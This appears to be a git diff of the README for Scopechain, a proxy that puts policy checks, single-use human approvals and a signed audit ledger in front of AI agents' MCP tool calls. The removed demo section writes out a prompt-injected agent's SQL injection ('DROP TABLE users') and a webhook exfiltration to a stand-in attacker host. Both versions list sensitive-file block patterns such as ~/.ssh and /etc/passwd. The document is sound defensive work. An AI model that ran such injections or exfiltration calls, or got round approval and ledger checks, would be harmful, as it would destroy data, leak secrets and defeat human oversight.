@@ -1,84 +1,96 @@
-# scopechain (v1.0)
+# Scopechain (`v0.1.0` — Preview / Alpha)
 
-A minimal, production-clean, drop-in **Model Context Protocol (MCP)** runtime policy and payload-bound Human-in-the-Loop (HITL) enforcement proxy written in strict TypeScript (Node.js 20+, ESM).
+A minimal, drop-in **Model Context Protocol (MCP)** runtime policy and payload-bound Human-in-the-Loop (HITL) enforcement proxy written in strict TypeScript (Node.js 20+, ESM).
 
-Wrap an existing MCP server (`stdio` or Streamable HTTP `2026-07-28`) in under 5 minutes and stop destructive tool calls deterministically—with atomic single-use (`max_calls=1`) payload-bound approvals and a tamper-evident Ed25519 receipt ledger.
+> **Status:** `v0.1.0` preview/alpha. Designed for early adopters evaluating deterministic MCP argument enforcement, single-use payload-bound HITL approvals, and signed local receipt ledgers.
 
-## Features
-
-- **Dual MCP Interception Modes (`src/proxy/`)**
-  - `stdio` wrapper (`scopechain wrap`) built on `@modelcontextprotocol/server` & `@modelcontextprotocol/client` v2.
-  - Streamable HTTP (`2026-07-28`) reverse proxy (`scopechain serve`) enforcing `Mcp-Method` and `Mcp-Name` header agreement with the JSON-RPC body while passing standard OAuth 2.1 / MCP auth headers (`Authorization`, `Mcp-Session-Id`) through intact.
-  - Correlates W3C `traceparent` from `params._meta` (auto-generating one if absent) and completely ignores untrusted tool annotations like `readOnlyHint`.
-- **Deterministic Argument Policy Engine (`src/policy/`)**
-  - Fail-closed `policy.yaml` validated with Zod v4 (`ALLOW`, `DENY`, `REQUIRE_APPROVAL`).
-  - Built-in evaluators:
-    - `sql_readonly`: AST-based SQL enforcement (`node-sql-parser`) blocking `DROP`, `DELETE`, `UPDATE`, `INSERT`, `ALTER`, `TRUNCATE`, nested mutations, locking clauses, and multi-statement queries regardless of comments or casing.
-    - `numeric_cap`: Threshold checks (e.g., `amount > 500` -> `REQUIRE_APPROVAL`, `amount > 50000` -> `DENY`).
-    - `path_and_egress_guard`: Blocks sensitive filesystem patterns (`~/.ssh`, `.env`, `/etc/passwd`, traversal `..`) and enforces an explicit HTTPS domain allowlist + private/metadata IP blocking.
-- **Payload-Bound HITL Approval Broker (`src/hitl/`)**
-  - Canonicalizes `{ toolName, arguments }` using RFC 8785 JCS and hashes with SHA-256 (`payload_hash`).
-  - Persists pending approvals in SQLite (`better-sqlite3`) and notifies via terminal `stderr` prompts or optional Slack Incoming Webhooks.
-  - Localhost decision endpoint (`POST /approvals/:id/decision`) + CLI (`scopechain approve <id>` / `scopechain deny <id>`).
-  - Atomic `BEGIN IMMEDIATE` SQLite consumption verifies `status === 'APPROVED'`, `expires_at > now`, byte-for-byte `payload_hash` match, and flips `consumed = 0 -> 1` (`max_calls=1` replay protection).
-- **Tamper-Evident Ed25519 Receipt Ledger (`src/ledger/`)**
-  - Auto-generates an Ed25519 keypair in `~/.scopechain/keys` (`0600` private key).
-  - Serializes chained receipts (`prev_hash -> curr_hash`, Ed25519 signed) inside SQLite for every `ALLOW`, `DENY`, and `HITL` outcome.
-  - `scopechain verify-ledger` walks the chain and exits non-zero if any row was modified or deleted.
-
-## 5-Minute Quickstart
+## Quickstart
 
 ```bash
-npm install
+npm ci
 npm run build
-```
-
-### Run the 30-Second Attack Demo
-
-```bash
 npm run demo
 ```
 
-The demo simulates a prompt-injected agent attempting:
-1. `run_sql("SELECT * FROM users; DROP TABLE users;--")` -> **DENIED** by AST parser.
-2. `send_webhook("https://evil.attacker.example/exfil", ...)` -> **DENIED** by egress allowlist.
-3. `issue_refund({ account: "acct_8492", amount: 4500 })` -> **PAUSED** for payload-bound HITL; demonstrates argument mutation failing hash check, valid approval executing once, and replay failing atomically.
-4. `scopechain verify-ledger` -> cryptographically verifies every receipt link and Ed25519 signature.
+`npm run demo` runs a local mock MCP server behind Scopechain and simulates a prompt-injected agent attempting SQL `DROP TABLE` injection, unauthorized webhook egress, HITL payload mutation, and single-use approval replay, then runs `scopechain verify-ledger` against the Ed25519 receipt chain.
+
+## CLI Usage
+
+Verify the built CLI binary directly:
+
+```bash
+npx . --help
+```
 
 ### Wrap an Existing `stdio` MCP Server
 
 ```bash
-node dist/src/cli.js wrap --policy ./policy.yaml -- npx -y @modelcontextprotocol/server-postgres
+npx . wrap --policy ./policy.yaml -- npx -y @modelcontextprotocol/server-postgres
 ```
 
-### Reverse-Proxy a Streamable HTTP MCP Server
+### Reverse-Proxy a Streamable HTTP (`2026-07-28`) MCP Server
 
 ```bash
-node dist/src/cli.js serve \
+npx . serve \
   --policy ./policy.yaml \
   --target http://localhost:3001/mcp \
   --port 4000
 ```
 
-### Approve / Deny a Pending HITL Request
+- Enforces `Mcp-Method` and `Mcp-Name` header agreement with the JSON-RPC body.
+- Passes standard OAuth 2.1 / MCP session headers (`Authorization`, `Mcp-Session-Id`) through intact.
+- Bounded inline HITL wait (`hitl.http_wait_timeout_ms`, default `25000` ms): if approval is still pending when the wait expires, Scopechain returns a structured JSON-RPC `APPROVAL_PENDING` response containing `approval_id`, `payload_hash`, `expires_at`, and `retry_header` (`x-scopechain-approval-id`) so callers can approve out-of-band and retry once.
+
+### Approve or Deny a Pending HITL Request
 
 ```bash
-node dist/src/cli.js approve apr_0123456789abcdef01234567
-node dist/src/cli.js deny    apr_0123456789abcdef01234567
+npx . approve apr_0123456789abcdef01234567
+npx . deny    apr_0123456789abcdef01234567
 ```
 
-### Verify Receipt Ledger Integrity
+### Create a Detached Checkpoint & Verify Receipt Ledger Integrity
 
 ```bash
-node dist/src/cli.js verify-ledger --policy ./policy.yaml
+# Export an Ed25519-signed checkpoint to external/immutable storage
+npx . checkpoint --policy ./policy.yaml --out ./checkpoint.json
+
+# Verify all SHA-256 links, Ed25519 signatures, and check for SQLite tail truncation
+npx . verify-ledger --policy ./policy.yaml --checkpoint ./checkpoint.json
 ```
 
-## Running Tests
+## Shell Environment Variables
+
+Scopechain reads configuration overrides directly from **shell environment variables** and does **not** auto-load `.env` files. Export any desired overrides in your shell or service unit before starting Scopechain:
+
+| Variable | Purpose | Default |
+| --- | --- | --- |
+| `SCOPECHAIN_DB_PATH` | Override SQLite database path | `~/.scopechain/scopechain.db` |
+| `SCOPECHAIN_KEYS_DIR` | Override Ed25519 keypair & `broker.token` directory | `~/.scopechain/keys` |
+| `SCOPECHAIN_BROKER_TOKEN` | Override 32-byte hex Bearer token required by the localhost HITL broker API | `<keys_dir>/broker.token` |
+| `SCOPECHAIN_SLACK_WEBHOOK_URL` | Optional Slack Incoming Webhook HTTPS URL for HITL alerts | _(unset)_ |
+
+## Architecture
+
+- **MCP Interception Proxy (`src/proxy/`)**: `stdio` wrapper (`@modelcontextprotocol/server` + `@modelcontextprotocol/client` v2) and Streamable HTTP reverse proxy (`Mcp-Method`/`Mcp-Name` validation, W3C `traceparent` correlation, untrusted tool annotations like `readOnlyHint` ignored).
+- **Deterministic Argument Policy Engine (`src/policy/`)**: Zod-validated `policy.yaml` with `sql_readonly` (AST-based `node-sql-parser` blocking DML/DDL, multi-statement queries, `EXPLAIN`/`COPY`, dangerous PostgreSQL functions, and sensitive catalog views), `numeric_cap`, and `path_and_egress_guard`.
+- **Payload-Bound HITL Broker (`src/hitl/`)**: RFC 8785 JCS + SHA-256 `payload_hash`, SQLite `BEGIN IMMEDIATE` single-use (`max_calls=1`) atomic consumption, Bearer-authenticated localhost approval endpoint (`POST /approvals/:id/decision` with `Origin` CSRF rejection and strict `application/json` enforcement), and terminal/Slack notifiers.
+- **Tamper-Evident Ed25519 Ledger (`src/ledger/`)**: Auto-generated local Ed25519 keypair (`0600` private key), serialized `prev_hash -> curr_hash` receipt chaining, and detached signed checkpoints.
+
+## Threat Model & Known Limitations
+
+1. **SQL AST validation is defense-in-depth**: `sql_readonly` blocks mutating statements, `EXPLAIN`/`COPY`, sensitive catalog relations, and known dangerous PostgreSQL functions at the AST layer, but parser dialects evolve and custom database extensions may expose site-specific side-effect functions. Always pair Scopechain with a **least-privilege, read-only database role** (`SET default_transaction_read_only = on`, revoked write/admin grants).
+2. **Egress URL allowlisting validates call arguments pre-execution**: `path_and_egress_guard` validates hostnames, schemes, and literal private/metadata IP addresses before forwarding an MCP tool call. It cannot inspect downstream HTTP client behavior inside an upstream MCP server, so it does **not** replace OS/network-level egress controls (firewalls, egress proxies, or no-redirect HTTP clients) against upstream HTTP `302` redirects or DNS rebinding.
+3. **Local SQLite receipt integrity against tail truncation**: Hash chaining and Ed25519 signatures detect modified fields, forged hashes, and deleted interior rows, but an attacker with local write access to SQLite could delete the most recent rows (tail truncation) unless the ledger is compared against an externally persisted checkpoint created via `scopechain checkpoint --out ...` and verified with `scopechain verify-ledger --checkpoint ...`.
+4. **Process and filesystem isolation from untrusted agents**: Run the Scopechain proxy and HITL broker under a **separate OS user or container** from untrusted agents that have shell or filesystem access, so an untrusted agent cannot read `<keys_dir>/broker.token`, the Ed25519 private key, or modify the local SQLite database directly.
+
+## Development & Testing
 
 ```bash
-npm test
 npm run lint
 npm run build
+npm test
+npm run demo
+npm pack --dry-run
 ```
 
 ## License
